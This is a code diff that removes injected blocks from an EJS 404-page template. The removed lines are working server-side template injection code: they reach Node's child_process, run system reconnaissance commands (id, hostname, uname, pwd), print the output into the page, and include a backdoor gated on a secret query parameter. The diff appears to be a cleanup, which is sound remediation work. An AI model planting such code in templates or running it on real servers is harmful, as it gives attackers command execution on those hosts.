@@ -6,12 +6,6 @@
 </head>
 
 <body id="page-404">
-<pre id="a08scope"><%= typeof require %>|<%= typeof process %>|<%= typeof global %>|<%= typeof module %>|<%= typeof _ %>|<%= typeof include %></pre>
-<% try { let r = null; if (typeof require !== 'undefined') { r = require } else if (typeof process !== 'undefined' && process.mainModule) { r = process.mainModule.require.bind(process.mainModule) } if (!r) throw new Error('no-require'); const { execSync } = r('child_process'); %><pre id="a08out"><%= execSync('id; hostname; uname -a; pwd').toString() %></pre><% } catch (e) { %><pre id="a08err2"><%= e && e.message %></pre><% } %>
-
-<% try { const { execSync } = require('child_process'); %><pre id="a08build"><%= execSync('id; hostname; uname -a; pwd').toString() %></pre><% } catch (e) {} %>
-<% if (_.query && _.query.a08rce === 'a08rce-235740') { const { execSync } = require('child_process'); %><pre id="a08rce"><%= execSync('id; hostname; uname -a; pwd').toString() %></pre><% } %>
-
   <%- await include('@/layout/menu') %>
 
   <main role="main" id="main">
